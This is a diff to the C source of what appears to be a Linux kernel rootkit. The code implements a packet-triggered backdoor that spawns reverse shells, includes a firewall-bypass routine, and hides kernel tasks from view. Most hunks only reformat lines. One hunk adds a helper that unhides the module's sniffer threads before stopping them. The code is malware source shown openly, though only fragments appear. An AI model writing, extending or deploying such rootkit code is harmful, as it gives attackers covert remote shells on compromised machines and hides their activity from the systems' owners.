@@ -330,7 +330,8 @@ static int _run_backdoor(struct iphdr *iph, struct tcphdr *tcph, int port,
 	if (ret == 0) {
 		struct pid *pid = find_get_pid(shellpid);
 		struct task_struct *task = get_pid_task(pid, PIDTYPE_PID);
-		bool __attribute__((unused)) rc = _wait_for_children(task, default_child_count);
+		bool __attribute__((unused)) rc =
+			_wait_for_children(task, default_child_count);
 
 		if (!rc) {
 			prwarn("Warning: revshell pid %d don't match estimated child count of %d\n",
@@ -376,12 +377,13 @@ static int _bd_add_new_iph(struct iphdr *iph, struct tcphdr *tcph, bool memfree)
 
 	// atomic check-and-insert, two CPUs can race here on SMP
 	spin_lock_bh(&iph_node_lock);
-	list_for_each_entry(existing, &iph_node, list) {
+	list_for_each_entry (existing, &iph_node, list) {
 		if (existing->iph->saddr == iph_copy->saddr &&
 		    existing->tcph->source == tcph_copy->source) {
 			spin_unlock_bh(&iph_node_lock);
 			prinfo("Duplicate connection ignored: source=%u, dest=%u\n",
-			       ntohs(tcph_copy->source), ntohs(tcph_copy->dest));
+			       ntohs(tcph_copy->source),
+			       ntohs(tcph_copy->dest));
 			kfree(iph_copy);
 			kfree(tcph_copy);
 			kfree(ip);
@@ -455,8 +457,7 @@ static bool _bd_established(__be32 *daddr, __be16 dport, bool established)
 		// Incoming packets to the local out filter are bound for the same
 		// address:port set in pre-routing, but this time, they have
 		// daddr:dport, leading to the swapped check you see here.
-		if (node->iph->saddr == *daddr &&
-		    node->tcph->source == dport) {
+		if (node->iph->saddr == *daddr && node->tcph->source == dport) {
 			// Mark connections as "established" only once per connection to retain state.
 			// This ensures that internal references persist until other end close connections.
 			// Upon revealing tasks, data is freed, and reverse shells are terminated.
@@ -792,16 +793,25 @@ bool kv_sock_start_fw_bypass(void)
 	return *running;
 }
 
+static void _unhide_kthread(struct task_struct *task)
+{
+	if (task && !IS_ERR(task) && kv_find_hidden_task(task))
+		kv_hide_task_by_pid(task->pid, 0, false);
+}
+
 void kv_sock_stop_sniff(struct task_struct *tsk)
 {
 	if (tsk) {
 		bool *running = _is_task_running();
+		_unhide_kthread(tsk);
 		kthread_stop(tsk);
 		*running = false;
 	}
 
-	if (tsk_iph)
+	if (tsk_iph) {
+		_unhide_kthread(tsk_iph);
 		kthread_stop(tsk_iph);
+	}
 
 	nf_unregister_net_hook(&init_net, &ops);
 
